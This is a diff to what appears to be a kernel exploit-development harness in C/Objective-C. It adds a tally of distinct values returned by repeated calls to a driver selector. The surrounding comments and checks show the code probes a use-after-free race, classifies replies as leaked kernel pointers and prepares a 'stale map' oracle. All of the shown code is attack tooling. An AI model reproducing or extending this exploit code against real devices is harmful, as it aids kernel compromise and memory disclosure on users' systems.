@@ -207,6 +207,11 @@ static void p192_guards(void) {
     SYNC();
     uint32_t shaped = 0, refused = 0, ok36 = 0, total = 0;
     uint64_t shapedVals[8]; memset(shapedVals, 0, sizeof shapedVals);
+    /* v7: the DISTINCT-VALUE ledger over the ok replies — one tap settles
+       (a) sel36 reads the freed slot (values vary / user-class) vs
+       (b) sel36 reads the CURRENT +0x90 descriptor (constant size/handle).
+       (b) closes the read-the-freed-slot theory and re-aims the racer. */
+    uint64_t dv[16]; uint32_t dvc[16]; uint32_t dvn = 0;
     for (int t = 0; t < 400; t++) {
         uint64_t in[3]; in[0] = rid; in[1] = 0; in[2] = 0x1000;   /* p122 law */
         uint64_t o1 = 0; uint32_t o1c = 1;
@@ -220,6 +225,9 @@ static void p192_guards(void) {
         total++;
         if (kr == 0) {
             ok36++;
+            uint32_t f = 0;
+            for (uint32_t i = 0; i < dvn; i++) if (dv[i] == o1) { dvc[i]++; f = 1; break; }
+            if (!f && dvn < 16) { dv[dvn] = o1; dvc[dvn] = 1; dvn++; }
             if ((o1 >> 32) == 0xfffffe00 || (o1 >> 36) == 0xfffffff) {
                 shaped++;
                 if (shaped <= 8) shapedVals[shaped-1] = o1;
@@ -230,6 +238,9 @@ static void p192_guards(void) {
        total, ok36, shaped, refused]);
     for (int i = 0; i < 8 && shapedVals[i]; i++)
         L([NSString stringWithFormat:@"  shaped 0x%llx", (unsigned long long)shapedVals[i]]);
+    L([NSString stringWithFormat:@"  distinct ok-reply values=%u (the (a)/(b) ledger)", dvn]);
+    for (uint32_t i = 0; i < dvn && i < 8; i++)
+        L([NSString stringWithFormat:@"  val 0x%llx x%u", (unsigned long long)dv[i], dvc[i]]);
 
     /* ---- S4: the oracle — the STALE MAP is [buf contents] ---- */
     SYNC();
